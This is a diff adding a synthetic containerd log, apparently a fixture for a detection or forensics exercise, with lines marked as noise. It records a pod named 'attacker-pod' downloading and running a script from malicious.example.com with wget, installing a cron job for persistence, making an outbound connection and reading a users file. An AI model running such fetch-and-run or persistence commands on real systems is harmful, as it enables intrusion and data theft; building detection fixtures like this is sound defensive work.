@@ -1,0 +1,16 @@
+2025-01-12T14:04:15Z containerd[3212]: exec pid=8101 pod=attacker-pod command="id"
+2025-01-12T14:04:20Z containerd[3212]: exec pid=8102 pod=dev-helper command="id"         # noise
+2025-01-12T14:05:41Z containerd[3212]: exec pid=8821 pod=attacker-pod command="wget http://malicious.example.com/payload.sh -O /tmp/payload.sh"
+2025-01-12T14:05:50Z containerd[3212]: exec pid=8822 pod=attacker-pod command="sh /tmp/payload.sh"
+2025-01-12T14:06:12Z containerd[3212]: exec pid=8823 pod=attacker-pod command="chmod +x /tmp/persist.sh"
+2025-01-12T14:06:30Z containerd[3212]: exec pid=8824 pod=attacker-pod command="crontab -l && echo '*/5 * * * * /tmp/persist.sh' | crontab -"
+2025-01-12T14:07:00Z containerd[3212]: healthcheck pod=metrics-scraper status=ok           # noise
+
+# cron-based persistence firing multiple times
+2025-01-12T14:10:00Z containerd[3212]: cronjob triggered in pod attacker-pod: executing /tmp/persist.sh
+2025-01-12T14:15:00Z containerd[3212]: cronjob triggered in pod attacker-pod: executing /tmp/persist.sh
+
+# exfil + noise traffic
+2025-01-12T14:12:55Z containerd[3212]: outbound connection from pod attacker-pod to 185.203.119.55:443
+2025-01-12T14:12:56Z containerd[3212]: outbound connection from pod dev-helper to 8.8.8.8:53
+2025-01-12T14:13:10Z containerd[3212]: pod attacker-pod executed "cat /app/data/users.csv"
